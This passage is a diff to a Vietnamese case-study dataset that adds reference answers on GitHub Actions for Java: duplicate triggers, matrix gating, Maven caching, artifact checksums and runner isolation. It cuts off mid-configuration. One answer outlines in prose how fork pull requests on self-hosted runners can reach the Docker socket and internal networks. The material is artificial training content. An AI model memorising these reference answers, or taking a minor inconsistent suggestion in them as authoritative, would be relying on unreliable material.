@@ -6,14 +6,236 @@ caseStudy:
         situation: "Một repository Java có workflow GitHub Actions chạy với cả sự kiện `push` trên mọi nhánh và `pull_request` vào `main`. Mỗi lần lập trình viên đẩy commit lên nhánh đang mở pull request, hai lượt CI gần như giống nhau cùng chạy; một job tạo release candidate còn vô tình được kích hoạt từ nhánh chưa duyệt. Nhóm cần phân tích cách chọn sự kiện, điều kiện thực thi và mức độ trùng lặp trước khi sửa quy trình."
         resolve: "Tách bạch sự kiện kích hoạt theo mục đích công việc: chỉ giới hạn `push` cho nhánh chính (`branches: [main]`) hoặc thẻ phát hành (`tags: ['v*']`), còn toàn bộ kiểm thử trước khi gộp dùng `pull_request` nhắm vào `main` để loại bỏ tình trạng chạy trùng hai lượt CI cho cùng một commit trên nhánh mở PR. Bổ sung khóa `concurrency` theo nhóm workflow và ref (kèm `cancel-in-progress: true` trên nhánh PR) nhằm tự động hủy lượt chạy cũ khi có commit mới. Với job tạo release candidate, loại khỏi luồng `pull_request` và gắn điều kiện `if: github.event_name == 'push' && github.ref == 'refs/heads/main'` (hoặc tách sang workflow riêng kích hoạt theo tag được bảo vệ)."
         knowledge: "Trong GitHub Actions, khai báo đồng thời `on: push` không lọc nhánh và `on: pull_request` sẽ kích hoạt hai workflow run song song mỗi khi đẩy code lên nhánh nội bộ đang mở PR. Phân tách luồng kiểm thử PR (`pull_request`) với luồng tích hợp/phát hành (`push` vào nhánh bảo vệ hoặc tag), kết hợp `concurrency` và điều kiện `if` theo `github.ref`, giúp tiết kiệm runner và ngăn phát hành nhầm từ nhánh chưa duyệt."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Khi cấu hình `on: [push, pull_request]` không lọc nhánh:
+          1. **Chạy trùng 2 lượt CI cho cùng 1 commit:** mỗi lần dev push lên nhánh `feat/payment` đang mở PR vào `main`, sự kiện `push` (trên nhánh `feat/payment`) và `pull_request` (nhắm vào `main`) cùng nổ song song, ngốn gấp đôi phút chạy runner và tạo trạng thái kiểm tra rối rắm.
+          2. **Rò rỉ luồng phát hành từ nhánh chưa duyệt:** job `build-rc` không lọc `github.event_name` và `github.ref` nên khi dev push nhánh `feat/*` hoặc mở PR, release candidate vẫn được đóng gói/đẩy lên từ code chưa qua code review!
+          3. **Chồng chạy commit cũ-mới:** nếu dev force-push 3 commit liên tiếp lên PR, cả 3 lượt chạy cùng ngốn runner mà không hủy lượt chạy cũ đã lỗi thời.
+
+          Phản ví dụ `.github/workflows/ci.yml` gây chạy trùng và phát hành nhầm:
+
+          ```yaml
+          on:
+            push:        # SAI: không lọc branches -> nổ trên mọi nhánh feat/*!
+            pull_request:
+              branches: [main]
+
+          jobs:
+            test:
+              runs-on: ubuntu-22.04
+              steps: [...]
+            release-candidate:
+              needs: test # SAI: không có điều kiện if -> chạy luôn trên cả PR & nhánh chưa duyệt!
+              runs-on: ubuntu-22.04
+              steps: [...]
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          Tách bạch rõ luồng **CI kiểm thử PR + tích hợp nhánh `main`** (`.github/workflows/java-ci.yml`) với `concurrency` chống chạy thừa và khóa chặt điều kiện chỉ tạo Release Candidate trên `push` vào `main`:
+
+          ```yaml
+          # .github/workflows/java-ci.yml
+          name: Java CI & Release Candidate
+
+          on:
+            push:
+              branches:
+                - main
+            pull_request:
+              branches:
+                - main
+
+          # Trên nhánh PR: tự động hủy lượt chạy cũ ngay khi có commit mới;
+          # Trên nhánh main: giữ cancel-in-progress = false để không hủy ngang lượt build/RC đang chạy!
+          concurrency:
+            group: ${{ github.workflow }}-${{ github.event.pull_request.number || github.ref }}
+            cancel-in-progress: ${{ github.event_name == 'pull_request' }}
+
+          permissions:
+            contents: read
+
+          jobs:
+            test:
+              runs-on: ubuntu-22.04
+              steps:
+                - name: Checkout source
+                  uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - name: Set up JDK 21
+                  uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                  with:
+                    distribution: temurin
+                    java-version: "21"
+                    cache: maven
+                - name: Run unit & integration tests
+                  run: ./mvnw -B verify
+
+            release-candidate:
+              needs: test
+              # CHỈ chạy khi code đã chính thức merge vào main (push lên refs/heads/main),
+              # tuyệt đối không chạy từ pull_request hay nhánh feature!
+              if: github.event_name == 'push' && github.ref == 'refs/heads/main'
+              runs-on: ubuntu-22.04
+              permissions:
+                contents: read
+                packages: write
+              steps:
+                - name: Checkout main
+                  uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - name: Set up JDK 21
+                  uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                  with:
+                    distribution: temurin
+                    java-version: "21"
+                    cache: maven
+                - name: Build & publish RC artifact
+                  run: ./mvnw -B -DskipTests package
+          ```
+
+          *(Khuyến nghị nâng cao: tách hẳn job `release-candidate` / `release` sang một tệp workflow riêng `.github/workflows/release.yml` với trigger `on: push: tags: ['v*']` kết hợp Tag Protection Ruleset để tránh trộn lẫn cấu hình CI và CD.)*
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm tra tĩnh cú pháp, biểu thức `if`/`concurrency` và trigger bằng `actionlint` và `gh`:**
+
+          ```bash
+          # Kiểm tra lỗi cú pháp YAML, biểu thức ${{ ... }} và permissions bằng actionlint
+          actionlint .github/workflows/java-ci.yml
+
+          # Sau khi đẩy PR thử nghiệm: xác nhận chỉ có đúng 1 workflow run (event=pull_request)
+          gh run list --workflow=java-ci.yml --limit 10
+          ```
+
+          - **Thực hành mở rộng:**
+            1. Kiểm tra trường hợp nhánh `feat/abc` đã push **trước** khi mở PR: khi dev chỉ push nhánh chưa mở PR, nếu vẫn muốn chạy test sớm trên nhánh nội bộ mà không tạo RC, dùng `push: branches-ignore: ['**']` hoặc tách 2 workflow riêng (một workflow test khi push nhánh, không chạy trùng nếu dùng `pull_request`).
+            2. Thử đẩy 2 commit cách nhau 5 giây lên cùng một PR và kiểm chứng trên UI GitHub Actions rằng run thứ nhất tự động chuyển trạng thái `Cancelled` bởi `concurrency`.
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Ứng dụng Spring Boot dùng GitHub Actions để kiểm thử trên JDK 17 và 21, đồng thời chạy trên Ubuntu và Windows bằng matrix. Một tổ hợp thất bại khi xử lý đường dẫn tệp, nhưng nhánh chính vẫn được nhóm phát hành đóng gói JAR vì họ chỉ nhìn kết quả thành công của tổ hợp Ubuntu/JDK 21. Đội kỹ thuật cần xác định tiêu chí kiểm thử bắt buộc và cách diễn giải kết quả các job matrix trước khi cho phép phát hành."
         resolve: "Thiết lập tiêu chí bắt buộc cho toàn bộ tổ hợp matrix trước khi cho phép đóng gói hoặc merge: không gắn `continue-on-error: true` cho các nền tảng mục tiêu chính thức, giữ kiểm tra đầy đủ (có thể dùng `fail-fast: false` để thu thập hết lỗi trên mọi OS/JDK) và cấu hình job đóng gói/phát hành phụ thuộc toàn bộ matrix (`needs: test-matrix`) để chỉ chạy khi tất cả tổ hợp đều thành công. Trên GitHub Branch Rulesets của nhánh `main`, yêu cầu bắt buộc một job tổng hợp kiểm tra trạng thái thành công của cả matrix; đồng thời khắc phục lỗi đường dẫn trên Windows bằng API chuẩn nền tảng (`java.nio.file.Path`) thay vì bỏ qua thất bại cục bộ."
         knowledge: "Trong `strategy.matrix`, mỗi tổ hợp tạo ra một job độc lập; nếu quy trình phát hành chỉ dựa vào kết quả xanh của một cấu hình quen thuộc (Ubuntu/JDK 21) thì sẽ bỏ lọt lỗi tương thích hệ điều hành hoặc phiên bản JDK. Sử dụng aggregator job phụ thuộc toàn bộ matrix làm status check bắt buộc trên nhánh bảo vệ giúp đảm bảo mọi biến thể được cam kết hỗ trợ đều phải vượt qua kiểm thử trước khi đóng gói."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Trong `strategy.matrix`, các tổ hợp (`ubuntu-22.04/17`, `ubuntu-22.04/21`, `windows-2022/17`, `windows-2022/21`) sinh ra 4 check độc lập. Lỗi quản trị thường gặp ở 2 chỗ:
+          1. **Dùng `continue-on-error: ${{ matrix.os == 'windows-2022' }}` hoặc chỉ gắn Branch Protection cho check `test (ubuntu-22.04, 21)`:** khiến lỗi thật trên Windows (`\` vs `/`, case-insensitive filesystem, CRLF) bị bỏ qua âm thầm!
+          2. **Thiếu Aggregator Gate Job:** mỗi khi thêm JDK 25 hoặc đổi tên matrix entry, phải sửa lại danh sách Required Status Checks trong Branch Ruleset rất dễ sót.
+
+          Phản ví dụ code Java nối đường dẫn cứng bằng `"/"` + cấu hình matrix che giấu lỗi Windows:
+
+          ```yaml
+          # SAI: bỏ qua thất bại trên Windows và không có job tổng hợp chặn package!
+          strategy:
+            matrix:
+              os: [ubuntu-22.04, windows-2022]
+              java: ["17", "21"]
+          continue-on-error: ${{ matrix.os == 'windows-2022' }}
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **1. Workflow Matrix đầy đủ với `fail-fast: false` + Aggregator Job `all-checks-passed` làm cổng bắt buộc duy nhất cho Branch Ruleset và `package`:**
+
+          ```yaml
+          # .github/workflows/matrix-verify.yml
+          name: Matrix Verification & Packaging
+
+          on:
+            pull_request:
+              branches: [main]
+            push:
+              branches: [main]
+
+          permissions:
+            contents: read
+
+          jobs:
+            test-matrix:
+              strategy:
+                fail-fast: false # Chạy hết cả 4 tổ hợp để thấy toàn bộ lỗi thay vì hủy các OS/JDK còn lại!
+                matrix:
+                  os: [ubuntu-22.04, windows-2022]
+                  java: ["17", "21"]
+              runs-on: ${{ matrix.os }}
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                  with:
+                    distribution: temurin
+                    java-version: ${{ matrix.java }}
+                    cache: maven
+                - name: Run Maven tests
+                  shell: bash
+                  run: ./mvnw -B test
+
+            # Aggregator Job: Đặt tên check cố định `all-checks-passed` trong Branch Ruleset của `main`!
+            all-checks-passed:
+              needs: test-matrix
+              if: always()
+              runs-on: ubuntu-22.04
+              steps:
+                - name: Enforce all matrix jobs succeeded
+                  run: |
+                    echo "test-matrix result: ${{ needs.test-matrix.result }}"
+                    if [[ "${{ needs.test-matrix.result }}" != "success" ]]; then
+                      echo "ERROR: One or more OS/JDK matrix combinations failed!"
+                      exit 1
+                    fi
+
+            package:
+              needs: all-checks-passed
+              if: github.event_name == 'push' && github.ref == 'refs/heads/main'
+              runs-on: ubuntu-22.04
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                  with:
+                    distribution: temurin
+                    java-version: "21"
+                - name: Package release JAR
+                  run: ./mvnw -B -DskipTests package
+          ```
+
+          **2. Khắc phục gốc lỗi xử lý đường dẫn trên Windows trong mã nguồn Java bằng `java.nio.file.Path` (`CrossPlatformPathResolver.java`):**
+
+          ```java
+          import java.nio.file.Path;
+
+          public class CrossPlatformPathResolver {
+              public static Path resolveConfigFile(Path baseDir, String env, String fileName) {
+                  // Chuẩn hóa đa nền tảng: dùng Path.resolve() thay vì nối chuỗi "/" hay "\\"
+                  return baseDir.resolve("config").resolve(env).resolve(fileName).normalize();
+              }
+
+              public static void main(String[] args) {
+                  Path base = Path.of("app", "runtime");
+                  Path resolved = resolveConfigFile(base, "prod", "application.yml");
+                  // Kiểm tra từng name element độc lập với File.separator của OS (Ubuntu "/" vs Windows "\")
+                  if (!resolved.endsWith(Path.of("config", "prod", "application.yml"))) {
+                      throw new AssertionError("Unexpected resolved path: " + resolved);
+                  }
+                  System.out.println("PASS: Cross-platform Path resolved cleanly: " + resolved);
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm tra tĩnh workflow, biên dịch lớp Java sửa lỗi đường dẫn và kiểm tra Branch Ruleset:**
+
+          ```bash
+          actionlint .github/workflows/matrix-verify.yml
+          javac CrossPlatformPathResolver.java && java CrossPlatformPathResolver
+          ```
+
+          Trên GitHub Repository Settings -> Rules -> Rulesets (`main`): bật **"Require status checks to pass"** và thêm duy nhất check **`all-checks-passed`** (không phụ thuộc cứng vào tên từng tổ hợp matrix).
+
+          - **Thực hành mở rộng:**
+            1. Chú ý điều kiện `if: always()` trên `all-checks-passed`: nếu thiếu `if: always()`, khi `test-matrix` fail, GitHub sẽ đánh dấu `all-checks-passed` là `skipped` — và một check `skipped` trong GitHub Branch Protection thường bị coi là **PASSED** (lỗ hổng kinh điển khiến PR đỏ vẫn merge được)! Có `if: always()` + kiểm tra `needs.test-matrix.result == 'success'` sẽ đảm bảo `all-checks-passed` trả về **failure** thật sự.
+            2. Nếu có biến thể thử nghiệm thực sự chưa cam kết hỗ trợ chính thức (ví dụ `java: "24-ea"`), dùng `exclude`/`include` đặt `experimental: true` tách hẳn thành một job không chặn release chứ không gắn `continue-on-error` lên OS chính thức.
         readmeRelated:
           anchorList: []
   - groupID: 2
@@ -23,21 +245,288 @@ caseStudy:
         situation: "Pipeline Maven trên GitHub-hosted runner dùng cache thư mục phụ thuộc để tăng tốc; cache key chỉ dựa vào tên nhánh, trong khi dự án vừa thay đổi `pom.xml`, BOM và phụ thuộc snapshot nội bộ. Sau thay đổi, job CI trên các nhánh cho kết quả khác với máy mới dựng sạch và có lúc lấy bản phụ thuộc cũ. Nhóm cần điều tra ranh giới giữa dữ liệu cache, cơ chế phân giải phụ thuộc và khả năng tái lập bản build."
         resolve: "Đổi cache key của `actions/cache` (hoặc `setup-java` cache) từ tên nhánh sang khóa gắn với hàm băm các tệp cấu hình phụ thuộc (như `${{ runner.os }}-maven-${{ hashFiles('**/pom.xml') }}`) để tự động làm mới cache ngay khi `pom.xml` hoặc BOM thay đổi. Với các phụ thuộc `-SNAPSHOT` nội bộ có thể cập nhật nội dung ở repository mà `pom.xml` không đổi hash, cần loại trừ thư mục chứa snapshot nội bộ khỏi phạm vi lưu cache (hoặc ép Maven cập nhật snapshot với cờ `-U`), và cấu hình job đóng gói phát hành chạy sạch không phụ thuộc cache cũ nhằm bảo đảm khả năng tái lập bản build (reproducible clean build)."
         knowledge: "`actions/cache` khôi phục nguyên trạng thư mục `~/.m2/repository` theo cache key hoặc tiền tố `restore-keys`; dùng tên nhánh làm key chính khiến thư viện cũ tích tụ qua nhiều thay đổi `pom.xml`. Cache chỉ phù hợp cho các bản phát hành bất biến (immutable release dependencies), không thích hợp để giữ `-SNAPSHOT` biến đổi liên tục vì làm sai lệch kết quả phân giải phụ thuộc giữa các lần chạy."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Cache trong GitHub Actions là **bất biến (immutable)** theo `key`: một khi `key: maven-${{ github.ref_name }}` đã được lưu cho nhánh `main`, suốt nhiều tuần sau mọi commit sửa `pom.xml` hay nâng BOM vẫn khôi phục nguyên xi tệp `~/.m2/repository` cũ và lưu đè lại không được! Hơn nữa, nếu giữ `-SNAPSHOT` nội bộ trong cache (kể cả khi `pom.xml` không đổi), Maven không tải bản snapshot mới từ Nexus/GitHub Packages cho tới khi hết chu kỳ `updatePolicy` (mặc định 1 ngày) -> dẫn tới build sai lệch với máy sạch.
+
+          Phản ví dụ cấu hình `actions/cache` theo tên nhánh:
+
+          ```yaml
+          # SAI: key chỉ theo tên nhánh -> sửa pom.xml không đổi key, rác thư viện cũ tích tụ vĩnh viễn!
+          - uses: actions/cache@v4
+            with:
+              path: ~/.m2/repository
+              key: maven-${{ github.ref_name }}
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **1. Cấu hình Cache chuẩn cho job CI nhanh (khóa theo `hashFiles('**/pom.xml')`, xóa thư mục snapshot nội bộ trước khi lưu cache hoặc ép `-U`):**
+
+          ```yaml
+          # Trích job `test` (nhanh nhờ cache release dependencies, nhưng an toàn trước SNAPSHOT)
+          - name: Cache Maven release dependencies
+            uses: actions/cache@5a3ec84eff668545956fd18022155c47e93e2684 # v4.2.3
+            with:
+              path: ~/.m2/repository
+              key: ${{ runner.os }}-m2-${{ hashFiles('**/pom.xml', '.mvn/wrapper/maven-wrapper.properties') }}
+              restore-keys: |
+                ${{ runner.os }}-m2-
+
+          - name: Purge internal SNAPSHOTs from restored cache before test
+            run: |
+              # Xóa nhóm artifact nội bộ biến đổi thường xuyên để Maven luôn tải mới bản sạch
+              rm -rf ~/.m2/repository/com/example/internal-*
+              ./mvnw -B -U verify
+          ```
+
+          *(Lưu ý: với `actions/setup-java@v4` hỗ trợ `cache: maven`, nó cũng tự tạo key theo `hashFiles('**/pom.xml')`; tuy nhiên vẫn cần bước xóa `SNAPSHOT` nội bộ hoặc dùng `-nsu` / `-U` tùy chính sách.)*
+
+          **2. Cấu hình Job đóng gói phát hành (Release Clean Build — tắt hoàn toàn cache cũ & bật strict checksums `-C` để đảm bảo 100% tái lập):**
+
+          ```yaml
+          release-package:
+            needs: test
+            if: github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v')
+            runs-on: ubuntu-22.04
+            steps:
+              - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+              - uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                with:
+                  distribution: temurin
+                  java-version: "21"
+                  # KHÔNG bật cache ở job release để loại trừ hoàn toàn nguy cơ nhiễm cache cũ
+              - name: Reproducible clean build (no snapshots, strict checksums)
+                run: ./mvnw -B -C clean verify -Denforcer.rules=requireReleaseDeps
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm tra cache hit/miss và xác minh bản release không phụ thuộc cache cũ:**
+
+          ```bash
+          actionlint .github/workflows/*.yml
+          # Trên local/CI: so sánh SHA-256 build có cache vs build sạch (-Dmaven.repo.local=/tmp/m2-fresh)
+          ./mvnw -B clean package -DskipTests -Dmaven.repo.local=/tmp/m2-fresh
+          sha256sum target/*.jar
+          ```
+
+          - **Thực hành mở rộng:**
+            1. Thử thêm một dòng dependency mới vào `pom.xml` và quan sát bước `actions/cache` trên GitHub Actions log: phải thấy `Cache not found for input keys: Linux-m2-<new_hash>`, fallback qua `restore-keys`, rồi ở cuối job lưu lại thành công `Cache saved with key: Linux-m2-<new_hash>`.
+            2. Tránh dùng `restore-keys` quá rộng nếu bạn phát hiện cache cũ phình > 2–3 GB (chạm trần 10 GB/repo của GitHub làm đẩy mất cache của các nhánh khác): có thể thêm job định kỳ xóa cache cũ qua `gh cache delete`.
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Trong workflow phát hành Java, job `test` kiểm thử một JAR được build từ commit đã duyệt, nhưng job `deploy` trên runner khác lại tự chạy Maven package một lần nữa; checksum JAR triển khai khác checksum bản đã kiểm thử. Hai job có thứ tự phụ thuộc đúng và cùng hiển thị trạng thái thành công. Nhóm cần thiết kế luồng lưu, truyền và xác minh build artifact giữa các job để duy trì đúng danh tính bản phát hành."
         resolve: "Loại bỏ bước chạy lại `mvn package` trong job `deploy` và thực hiện truyền chính xác tệp JAR đã kiểm thử giữa các job: cuối job dựng/kiểm thử (`test`), tính mã băm `SHA-256` của tệp JAR rồi đẩy cả JAR và tệp checksum lên bằng `actions/upload-artifact`; tại job `deploy` (có `needs: test`), tải lại đúng artifact đó qua `actions/download-artifact` trên runner mới và chạy kiểm chứng `sha256sum -c` trước khi triển khai. Đối với quy trình phát hành chuẩn, kết hợp đẩy artifact lên kho lưu trữ bất biến (như GitHub Packages) và ghi nhận checksum vào hồ sơ triển khai."
         knowledge: "Mỗi job trong GitHub Actions thực thi trên một máy ảo runner độc lập không chia sẻ ổ đĩa cục bộ; việc đóng gói lại ở job sau tạo ra binary mới có thể khác checksum (do timestamp, plugin đóng gói hoặc phụ thuộc động) và chưa hề qua bước kiểm thử trước đó. Sử dụng Workflow Artifacts (`upload-artifact`/`download-artifact`) truyền tệp nhị phân kèm đối chiếu SHA-256 giúp tuân thủ nguyên tắc Build Once, Deploy Verified."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Mỗi job trong GitHub Actions chạy trên một **VM runner độc lập sạch tinh**. Khi job `deploy` chạy lại `./mvnw package` thay vì dùng lại tệp JAR từ job `build-and-test`:
+          1. Hai lần đóng gói tạo ra hai tệp JAR có **SHA-256 khác nhau** (do timestamp bên trong ZIP/MANIFEST hoặc dependency động).
+          2. Tệp JAR đưa lên production thực chất **chưa hề được kiểm thử** ở job `test` trước đó — vi phạm nguyên tắc **Build Once, Deploy Verified**!
+
+          Phản ví dụ workflow đóng gói lại ở job `deploy`:
+
+          ```yaml
+          jobs:
+            build-and-test:
+              runs-on: ubuntu-22.04
+              steps:
+                - run: ./mvnw -B verify
+            deploy:
+              needs: build-and-test
+              runs-on: ubuntu-22.04
+              steps:
+                - uses: actions/checkout@v4
+                - run: ./mvnw -B -DskipTests package   # SAI: tạo ra binary KHÁC với bản vừa test!
+                - run: ./scripts/deploy.sh target/app.jar
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          Workflow **Build Once, Verify Digest Across Jobs** (tính `sha256sum` tại `build-and-test`, xuất `artifact_digest` qua job `outputs`, upload & download bằng `actions/upload-artifact@v4` / `download-artifact@v4`, kiểm chứng `sha256sum -c` khớp 100% trước khi deploy):
+
+          ```yaml
+          # .github/workflows/build-once-deploy.yml
+          name: Build Once and Deploy Verified JAR
+
+          on:
+            push:
+              branches: [main]
+
+          permissions:
+            contents: read
+
+          jobs:
+            build-and-test:
+              runs-on: ubuntu-22.04
+              outputs:
+                jar_sha256: ${{ steps.checksum.outputs.sha256 }}
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                  with:
+                    distribution: temurin
+                    java-version: "21"
+                - name: Build and verify JAR
+                  run: ./mvnw -B clean verify
+                - name: Compute immutable SHA-256 checksum
+                  id: checksum
+                  run: |
+                    mkdir -p dist
+                    cp target/order-service-*.jar dist/order-service.jar
+                    (cd dist && sha256sum order-service.jar > order-service.jar.sha256)
+                    HASH=$(awk '{print $1}' dist/order-service.jar.sha256)
+                    echo "sha256=${HASH}" >> "${GITHUB_OUTPUT}"
+                - name: Upload tested artifact & checksum
+                  uses: actions/upload-artifact@ea165f8d65b6e75b54faa44dc5f2507625b31e81 # v4.6.2
+                  with:
+                    name: tested-order-jar-${{ github.sha }}
+                    path: dist/
+                    retention-days: 7
+                    if-no-files-found: error
+
+            deploy:
+              needs: build-and-test
+              environment: production
+              runs-on: ubuntu-22.04
+              steps:
+                # KHÔNG chạy mvn package lại ở đây!
+                - name: Download verified artifact from build-and-test
+                  uses: actions/download-artifact@95815c38cf2ff2164869cbab79da8d1f422b3e81 # v4.2.1
+                  with:
+                    name: tested-order-jar-${{ github.sha }}
+                    path: ./release-dist
+                - name: Verify SHA-256 matches tested job output before deploy
+                  run: |
+                    cd release-dist
+                    sha256sum -c order-service.jar.sha256
+                    ACTUAL=$(awk '{print $1}' order-service.jar.sha256)
+                    if [[ "${ACTUAL}" != "${{ needs.build-and-test.outputs.jar_sha256 }}" ]]; then
+                      echo "ERROR: Checksum mismatch! Expected=${{ needs.build-and-test.outputs.jar_sha256 }}, Actual=${ACTUAL}"
+                      exit 1
+                    fi
+                    echo "Verified identical tested JAR digest: ${ACTUAL}"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm tra tĩnh workflow và xác minh hành vi `upload-artifact@v4`:**
+
+          ```bash
+          actionlint .github/workflows/build-once-deploy.yml
+          ```
+
+          Khi chạy trên GitHub Actions, đối chiếu log của bước `Compute immutable SHA-256 checksum` ở job `build-and-test` với bước `Verify SHA-256` ở job `deploy` (kèm digest tự động mà `actions/upload-artifact@v4` hiển thị trên UI Run Summary).
+
+          - **Thực hành mở rộng:**
+            1. Thay vì chỉ lưu trong Workflow Artifact tạm thời (tối đa 90 ngày), ở cuối job `build-and-test` (hoặc job `publish`), đẩy bản JAR đã test lên **GitHub Packages / Nexus / Artifactory** hoặc tạo **GitHub Build Provenance Attestation** (`actions/attest-build-provenance`) gắn với chính SHA-256 đó.
+            2. Lưu ý nâng cấp từ `upload-artifact@v3` lên `v4`: `v4` không cho phép upload ghi đè cùng tên artifact hai lần trong cùng một workflow run — luôn gắn `-${{ strategy.job-index }}` nếu upload từ matrix job!
         readmeRelated:
           anchorList: []
       - index: 2
         situation: "Đội DevOps chuyển job đóng gói container sang self-hosted runner để dùng Docker daemon và mạng registry nội bộ; runner này cũng nhận công việc từ pull request do cộng tác viên bên ngoài gửi. Sau vài lần chạy, có tệp tạm và thông tin cấu hình còn sót giữa các job, trong khi các job release thường chờ runner rảnh. Nhóm phải đánh giá việc phân bổ runner, cách ly tác vụ và phạm vi tài nguyên mà workflow có thể truy cập."
         resolve: "Tách biệt hoàn toàn runner theo ranh giới tin cậy và loại tải: cấm tuyệt đối các pull request từ fork hoặc cộng tác viên bên ngoài chạy trên self-hosted runner có kết nối Docker daemon và mạng registry nội bộ — mọi PR bên ngoài phải chạy trên GitHub-hosted runner cô lập hoàn toàn. Với cụm self-hosted runner nội bộ, chuyển sang cơ chế **ephemeral runner** (tạo mới sạch sẽ và tự hủy sau đúng một job, ví dụ qua Actions Runner Controller hoặc `--ephemeral`) để loại bỏ tệp tạm và thông tin cấu hình sót lại giữa các job, đồng thời phân nhóm Runner Group riêng (`runs-on: self-hosted-release`) để các job release không bị xếp hàng chờ sau các job build thường."
         knowledge: "Dùng chung self-hosted runner cho PR từ fork bên ngoài tạo lỗ hổng nghiêm trọng vì mã độc trong PR có thể truy cập mạng nội bộ, chiếm quyền Docker socket hoặc cài mã độc tồn lưu trên máy chủ runner giữa các lần chạy. Mô hình Ephemeral Runner kết hợp phân tách Runner Groups theo mức độ tin cậy và độ ưu tiên đảm bảo cách ly môi trường sạch, an toàn và đáp ứng SLA phát hành."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Cấu hình `runs-on: [self-hosted]` dùng chung cho mọi sự kiện trên public/open-source hoặc repo có contributor ngoài phạm phải 3 lỗ hổng nghiêm trọng:
+          1. **RCE vào mạng nội bộ & Docker host:** Kẻ tấn công gửi PR từ fork sửa `./mvnw` hoặc `Dockerfile`, đẩy thẳng lên `self-hosted` runner -> truy cập được **Docker socket (`/var/run/docker.sock`)** (leo lên root host!), đọc AWS/K8s metadata nội bộ và pivot vào registry/DB nội bộ.
+          2. **Runner bẩn & Persistence (Stateful contamination):** Self-hosted runner chạy dạng persistent giữ nguyên `/tmp`, Docker cache, `~/.docker/config.json` (token registry!) giữa job trước và job sau.
+          3. **Tranh chấp hàng đợi (Noisy neighbor):** Hàng chục PR build chậm chiếm sạch runner khiến job release khẩn cấp bị treo chờ.
+
+          Phản ví dụ workflow cho phép PR bất kỳ chạy trên self-hosted runner:
+
+          ```yaml
+          on: [pull_request, push]
+          jobs:
+            build-docker:
+              # NGUY HIỂM: PR từ fork ngoài có thể chạy mã độc ngay trên hạ tầng nội bộ!
+              runs-on: self-hosted
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **1. Phân tách rạch ròi `runs-on` trong Workflow theo Trust Boundary (PR dùng GitHub-hosted runner; chỉ nhánh được bảo vệ/release mới vào nhóm `self-hosted` riêng):**
+
+          ```yaml
+          # .github/workflows/secure-runner-split.yml
+          name: Secure Runner Isolation Pipeline
+
+          on:
+            pull_request:
+              branches: [main]
+            push:
+              tags: ["v*"]
+
+          permissions:
+            contents: read
+
+          jobs:
+            # Tầng 1 (Untrusted PRs / Forks): Chạy 100% trên GitHub-hosted runner cô lập hoàn toàn
+            pr-verify:
+              if: github.event_name == 'pull_request'
+              runs-on: ubuntu-22.04
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - name: Build & test in isolated GitHub-hosted VM
+                  run: ./mvnw -B verify
+
+            # Tầng 2 (Trusted Releases only): Chạy trên Ephemeral Self-Hosted Runner Group riêng cho release
+            release-container:
+              if: github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v')
+              runs-on:
+                group: internal-release-runners # Runner Group cấu hình trên GitHub Org: chỉ cấp cho repo/nhánh tin cậy!
+                labels: [ephemeral, linux-x64]
+              environment: production
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - name: Build rootless/BuildKit image and push to internal registry
+                  run: |
+                    echo "Running inside clean ephemeral runner $(hostname)"
+                    # Dùng buildctl/kaniko rootless thay vì chia sẻ trực tiếp docker.sock của host!
+          ```
+
+          **2. Cấu hình Actions Runner Controller (ARC `AutoscalingRunnerSet`) triển khai Ephemeral Runner sạch trên Kubernetes (tự xóa Pod sau đúng 1 job, không mount Docker socket host):**
+
+          ```yaml
+          # arc-release-runners-values.yaml (Helm values cho Actions Runner Controller)
+          githubConfigUrl: "https://github.com/example-org"
+          runnerGroup: "internal-release-runners"
+          minRunners: 1   # Giữ 1 runner ấm cho job release không phải đợi lâu
+          maxRunners: 5
+          containerMode:
+            type: "kubernetes" # Mỗi job chạy pod riêng sạch sẽ và bị tiêu hủy ngay sau khi hoàn tất!
+          template:
+            spec:
+              containers:
+                - name: runner
+                  image: ghcr.io/actions/actions-runner:2.321.0
+                  resources:
